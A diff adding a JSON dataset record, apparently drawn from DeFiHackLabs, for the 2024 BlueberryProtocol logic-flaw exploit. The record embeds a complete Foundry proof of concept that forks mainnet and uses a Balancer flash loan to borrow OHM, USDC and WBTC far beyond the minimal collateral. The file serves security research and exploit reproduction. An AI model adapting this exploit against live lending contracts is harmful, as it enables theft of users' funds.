@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20240223_blueberryprotocol",
+  "slug": "blueberryprotoc_logicflaw",
+  "vuln_type": "logic flaw",
+  "protocol_name": "BlueberryProtocol",
+  "attack_date": "2024-02-23",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "BlueberryProtocol - logic flaw - Lost: ~1,400,000 USD - Lost: ~1,400,000 USD",
+  "poc_template": "import \"forge-std/Test.sol\";\n\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : ~$1,400,000 USD\n// Attacker : https://etherscan.io/address/0xc0ffeebabe5d496b2dde509f9fa189c25cf29671 (whitehat)\n// Attack Contract : https://etherscan.io/address/0x3aa228a80f50763045bdfc45012da124bd0a6809\n// Vulnerable Contract : https://etherscan.io/address/0xffadb0bba4379dfabfb20ca6823f6ec439429ec2\n// Attack Tx : https://etherscan.io/tx/0xf0464b01d962f714eee9d4392b2494524d0e10ce3eb3723873afd1346b8b06e4\n\n// @Info\n// Vulnerable Contract Code : https://etherscan.io/address/0xffadb0bba4379dfabfb20ca6823f6ec439429ec2#code\n\n// @Analysis\n// https://twitter.com/blueberryFDN/status/1760865357236211964\n\ninterface IMarketFacet {\n    function enterMarkets(\n        address[] calldata vTokens\n    ) external returns (uint256[] memory);\n}\n\ninterface bBep20Interface {\n    function transfer(address dst, uint256 amount) external returns (bool);\n\n    function approve(address spender, uint256 amount) external returns (bool);\n\n    function balanceOf(\n        address owner\n    ) external view returns (uint256);\n\n    /**\n     * User Interface **\n     */\n    function mint(\n        uint256 mintAmount\n    ) external returns (uint256);\n\n    function borrow(\n        uint256 borrowAmount\n    ) external returns (uint256);\n}\n\ncontract ContractTest is Test {\n    WETH9 private WETH = WETH9(0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2);\n    IERC20 private OHM = IERC20(0x64aa3364F17a4D01c6f1751Fd97C2BD3D7e7f1D5);\n    IERC20 private USDC = IERC20(0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48);\n    IERC20 private WBTC = IERC20(0x2260FAC5E5542a773Aa44fBCfeDf7C193bc2C599);\n\n    bBep20Interface private bWETH = bBep20Interface(0x643d448CEa0D3616F0b32E3718F563b164e7eDd2);\n    bBep20Interface private bOHM = bBep20Interface(0x08830038A6097C10f4A814274d5A68E64648d91c);\n    bBep20Interface private bUSDC = bBep20Interface(0x649127D0800a8c68290129F091564aD2F1D62De1);\n    bBep20Interface private bWBTC = bBep20Interface(0xE61ad5B0E40c856E6C193120Bd3fa28A432911B6);\n\n    IMarketFacet BlueberryProtocol = IMarketFacet(0xfFadB0bbA4379dFAbFB20CA6823F6EC439429ec2);\n\n    IBalancerVault balancer = IBalancerVault(0xBA12222222228d8Ba445958a75a0704d566BF2C8);\n\n    Uni_Router_V3 pool = Uni_Router_V3(0xE592427A0AEce92De3Edee1F18E0157C05861564);\n\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\", 19_287_289 - 1);\n        vm.label(address(this), \"AttackContract\");\n        vm.label(address(WETH), \"WETH\");\n        vm.label(address(OHM), \"OHM\");\n        vm.label(address(USDC), \"USDC\");\n        vm.label(address(WBTC), \"WBTC\");\n        vm.label(address(bWETH), \"bWETH\");\n        vm.label(address(bOHM), \"bOHM\");\n        vm.label(address(bUSDC), \"bUSDC\");\n        vm.label(address(bWBTC), \"bWBTC\");\n\n        vm.label(address(BlueberryProtocol), \"BlueberryProtocol\");\n\n        vm.label(address(balancer), \"balancer\");\n        vm.label(address(pool), \"pool\");\n    }\n\n    function approveAll() internal {\n        WETH.approve(address(bWETH), type(uint256).max);\n        OHM.approve(address(pool), type(uint256).max);\n    }\n\n    function testAttack() public {\n        vm.deal(address(this), 0.000000000000009997 ether);\n        WETH.deposit{value: 0.000000000000009997 ether}();\n        approveAll();\n        address[] memory tokens = new address[](1);\n        tokens[0] = address(WETH);\n        uint256[] memory amounts = new uint256[](1);\n        amounts[0] = 1_000_000_000_000_000_000;\n        balancer.flashLoan(address(this), tokens, amounts, new bytes(1)); // borrow BUSD\n    }\n\n    function receiveFlashLoan(\n        IERC20[] memory tokens,\n        uint256[] memory amounts,\n        uint256[] memory feeAmounts,\n        bytes memory userData\n    ) external {\n        address[] memory tokenList = new address[](1);\n        tokenList[0] = address(bWETH);\n        BlueberryProtocol.enterMarkets(tokenList);\n        bWETH.mint(1_000_000_000_000_000_000);\n        bOHM.borrow(8_616_071_267_266);\n        bUSDC.borrow(913_262_603_416);\n        bWBTC.borrow(686_690_100);\n        Uni_Router_V3.ExactOutputSingleParams memory params = Uni_Router_V3.ExactOutputSingleParams({\n            tokenIn: address(OHM),\n            tokenOut: address(WETH),\n            fee: 3000,\n            recipient: address(this),\n            deadline: type(uint256).max,\n            amountOut: 999_999_999_999_999_999,\n            amountInMaximum: type(uint256).max,\n            sqrtPriceLimitX96: 0\n        });\n        pool.exactOutputSingle(params);\n        WETH.transfer(address(balancer), 1_000_000_000_000_000_000);\n    }\n\n    receive() external payable {}\n    fallback() external payable {}\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2024-02/BlueberryProtocol_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~1,400,000 USD"
+  }
+}
